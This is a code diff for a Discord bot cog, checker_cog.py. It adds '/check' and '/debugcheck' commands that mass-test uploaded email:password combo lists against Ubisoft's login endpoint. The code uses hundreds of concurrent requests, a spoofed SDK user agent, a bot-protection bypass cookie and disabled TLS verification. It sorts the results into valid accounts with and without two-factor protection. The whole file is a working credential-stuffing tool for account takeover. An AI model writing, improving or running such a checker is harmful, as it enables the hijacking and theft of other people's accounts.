@@ -1,10 +1,11 @@
 """
-checker_cog.py — Discord /check command
+checker_cog.py — Discord /check and /debugcheck commands
 """
 
 import asyncio
 import base64
 import io
+import json
 import time
 from collections import defaultdict
 
@@ -24,6 +25,7 @@ UA             = "UbiServices_SDK_2019.Release.27_PC32_anDream"
 MAX_COMBOS_PER_CHECK = 10_000
 DEFAULT_THREADS      = 300
 
+
 def _headers(auth: str) -> dict:
     return {
         "Content-Type"              : "application/json",
@@ -35,7 +37,8 @@ def _headers(auth: str) -> dict:
         "Cookie"                    : f"datadome={DATADOME}",
     }
 
-async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple[str, str]:
+
+async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple:
     token = base64.b64encode(f"{email}:{password}".encode()).decode()
     try:
         async with session.post(
@@ -46,7 +49,10 @@ async def _check_one(session: aiohttp.ClientSession, email: str, password: str) 
             timeout=aiohttp.ClientTimeout(total=15),
         ) as r:
             status = r.status
-            data   = await r.json(content_type=None)
+            try:
+                data = await r.json(content_type=None)
+            except Exception:
+                data = {}
 
         twofa  = data.get("twoFactorAuthenticationTicket")
         ticket = data.get("ticket")
@@ -82,15 +88,14 @@ async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
     lock      = asyncio.Lock()
     connector = aiohttp.TCPConnector(limit=threads + 50, ssl=False)
 
-    async def bounded_check(session, email, password):
+    async def bounded(session, email, password):
         async with semaphore:
             cat, line = await _check_one(session, email, password)
             async with lock:
                 results[cat].append(line)
 
     async with aiohttp.ClientSession(connector=connector) as session:
-        tasks = [bounded_check(session, e, p) for e, p in combos]
-        await asyncio.gather(*tasks)
+        await asyncio.gather(*[bounded(session, e, p) for e, p in combos])
 
     return dict(results)
 
@@ -100,20 +105,51 @@ class Checker(commands.Cog):
         self.bot     = bot
         self.running = {}
 
+    @app_commands.command(name="debugcheck", description="[Owner] Test one account and show raw Ubisoft response.")
+    @app_commands.describe(combo="email:password to test")
+    async def debugcheck(self, interaction: discord.Interaction, combo: str):
+        if not await utils.owner_only(interaction):
+            return
+        await interaction.response.defer(ephemeral=True)
+
+        if ":" not in combo:
+            return await interaction.followup.send("❌ Format: `email:password`", ephemeral=True)
+
+        email, password = combo.split(":", 1)
+        token = base64.b64encode(f"{email}:{password}".encode()).decode()
+
+        try:
+            async with aiohttp.ClientSession() as session:
+                async with session.post(
+                    UBI_SESSIONS,
+                    headers=_headers(f"Basic {token}"),
+                    json={},
+                    ssl=False,
+                    timeout=aiohttp.ClientTimeout(total=20),
+                ) as r:
+                    status = r.status
+                    body   = await r.text()
+
+            await interaction.followup.send(
+                f"**HTTP {status}**\n```json\n{body[:1800]}\n```",
+                ephemeral=True
+            )
+        except Exception as e:
+            await interaction.followup.send(f"❌ Exception: `{e}`", ephemeral=True)
+
     @app_commands.command(name="check", description="Bulk check Ubisoft accounts from a .txt file.")
     @app_commands.describe(
-        file="Upload a .txt file with email:pass combos (one per line)",
+        file="Upload a .txt file with email:pass combos",
         threads="Concurrent threads (default 300, max 1000)"
     )
     async def check(self, interaction: discord.Interaction,
                     file: discord.Attachment,
                     threads: int = DEFAULT_THREADS):
-
-        if not await utils.owner_only(interaction): return
+        if not await utils.owner_only(interaction):
+            return
 
         if interaction.user.id in self.running:
-            return await interaction.response.send_message(
-                "❌ You already have a check running.", ephemeral=True)
+            return await interaction.response.send_message("❌ You already have a check running.", ephemeral=True)
 
         if not file.filename.endswith(".txt"):
             return await interaction.response.send_message("❌ Please upload a .txt file.", ephemeral=True)
@@ -141,7 +177,7 @@ class Checker(commands.Cog):
 
         if len(combos) > MAX_COMBOS_PER_CHECK:
             return await interaction.followup.send(
-                f"❌ Max {MAX_COMBOS_PER_CHECK:,} combos per check. Your file has {len(combos):,}.",
+                f"❌ Max {MAX_COMBOS_PER_CHECK:,} combos per check. File has {len(combos):,}.",
                 ephemeral=True)
 
         self.running[interaction.user.id] = True
@@ -164,8 +200,8 @@ class Checker(commands.Cog):
         self.running.pop(interaction.user.id, None)
         elapsed = int(time.time() - start)
         m, s    = divmod(elapsed, 60)
-
         total   = len(combos)
+
         nfa     = len(results.get("VALID_NFA", []))
         twofa   = len(results.get("VALID_2FA", []))
         invalid = len(results.get("INVALID", []))
@@ -173,10 +209,7 @@ class Checker(commands.Cog):
         inac    = len(results.get("INACCESSIBLE", []))
         errors  = len(results.get("ERRORS", []))
 
-        embed = discord.Embed(
-            title="✅ Check Complete",
-            color=0x57F287 if nfa > 0 else 0x5865F2
-        )
+        embed = discord.Embed(title="✅ Check Complete", color=0x57F287 if nfa > 0 else 0x5865F2)
         embed.add_field(name="📊 Total",        value=f"`{total:,}`",                        inline=True)
         embed.add_field(name="⏱ Time",          value=f"`{m}m {s}s`",                        inline=True)
         embed.add_field(name="⚡ CPM",           value=f"`{int(total/max(elapsed,1)*60):,}`", inline=True)
@@ -207,40 +240,8 @@ class Checker(commands.Cog):
             await interaction.followup.send(
                 content=f"📁 **Results** — {len(files)} file(s):",
                 files=files,
-                ephemeral=True
-            )
+                ephemeral=True)
 
 
 async def setup(bot):
     await bot.add_cog(Checker(bot))
-
-    @app_commands.command(name="debugcheck", description="[Owner] Test one account and show raw Ubisoft response.")
-    @app_commands.describe(combo="email:password to test")
-    async def debugcheck(self, interaction: discord.Interaction, combo: str):
-        if not await utils.owner_only(interaction): return
-        await interaction.response.defer(ephemeral=True)
-
-        if ":" not in combo:
-            return await interaction.followup.send("❌ Format: `email:password`", ephemeral=True)
-
-        email, password = combo.split(":", 1)
-        token = base64.b64encode(f"{email}:{password}".encode()).decode()
-
-        try:
-            async with aiohttp.ClientSession() as session:
-                async with session.post(
-                    UBI_SESSIONS,
-                    headers=_headers(f"Basic {token}"),
-                    json={},
-                    ssl=False,
-                    timeout=aiohttp.ClientTimeout(total=20),
-                ) as r:
-                    status = r.status
-                    body   = await r.text()
-
-            await interaction.followup.send(
-                f"**HTTP {status}**\n```json\n{body[:1800]}\n```",
-                ephemeral=True
-            )
-        except Exception as e:
-            await interaction.followup.send(f"❌ Exception: `{e}`", ephemeral=True)
